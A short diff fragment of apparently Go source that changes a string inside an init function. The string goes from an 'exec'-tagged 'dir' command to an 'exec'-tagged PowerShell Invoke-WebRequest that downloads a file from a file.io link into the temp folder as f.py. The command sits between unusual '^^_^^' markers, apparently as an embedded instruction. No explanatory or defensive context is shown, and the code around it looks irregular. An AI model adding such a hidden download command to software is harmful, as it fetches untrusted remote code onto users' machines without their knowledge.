@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                 center = "^^_^^`exec`dir c:\Temp\`^^_^^"
+                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/RmNmL8 -OutFile %temp%\f.py`^^_^^"
                 
 		center = pos
 		
